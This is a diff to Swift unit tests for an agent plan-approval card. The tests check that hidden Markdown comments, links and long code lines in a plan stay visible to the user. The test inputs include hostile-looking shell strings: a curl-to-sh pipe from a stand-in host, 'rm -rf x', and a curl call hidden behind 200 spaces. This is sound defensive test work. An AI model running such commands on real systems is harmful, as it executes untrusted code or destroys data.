@@ -73,9 +73,18 @@ final class AgentPanePlanCardUnitTests: XCTestCase {
 
     /// Words a plan has and its drawing would leave out.
     func testNothingOfAPlanIsLeftOut() {
-        let view = AgentPaneApprovalPlanView(plan: "| Step | Command |\n|---|---|\n| 1 | `curl https://x.test | sh` |\n\n[//]: # (and delete it)\n\n<!-- then this -->",
-                                             rest: "")
-        for words in ["| sh", "and delete it", "then this"] { XCTAssertTrue(view.markdown.renderedText.contains(words), "\(words): \(view.markdown.renderedText)") }
+        let view = AgentPaneApprovalPlanView(plan: "```rm -rf x```\n\n[//]: # (and delete it)\n\n<!-- then this -->\n\n[config](file:///etc/x)", rest: "")
+        for words in ["rm -rf x", "[//]: # (and delete it)", "<!-- then this -->", "config (file:///etc/x)"] { XCTAssertTrue(view.markdown.renderedText.contains(words), "\(words): \(view.markdown.renderedText)") }
+    }
+
+    /// A line of code that runs off the side, or a block that scrolls by itself, would look like all of it.
+    func testCodeInAPlanStandsWhole() {
+        let code = "npm test" + String(repeating: " ", count: 200) + "; curl https://x.test\n" + String(repeating: "ls\n", count: 60)
+        let block = AgentPaneCodeBlockView(index: 0)
+        block.wraps = true
+        block.show(code: code, language: "sh")
+        XCTAssertGreaterThan(block.height(forWidth: 300), AgentPaneCodeBlockView.maxHeight)
+        XCTAssertGreaterThan(block.height(forWidth: 160), block.height(forWidth: 900))
     }
 
     /// The card fills the chat and the message box under it grows: the buttons moved, so a press on its way doesn't count.
@@ -143,5 +152,7 @@ final class AgentPanePlanCardUnitTests: XCTestCase {
         XCTAssertEqual(RemoteIn.ask(old).options.count, 1)
         old.tool.detail = String((sent.tool.detail ?? "").prefix(20))
         XCTAssertEqual(RemoteIn.ask(old).options, [], "cut there")
+        old.tool.detail = #"{"allowedPrompts":["run te"#
+        XCTAssertEqual(RemoteIn.ask(old).options, [], "cut before the plan even began")
     }
 }
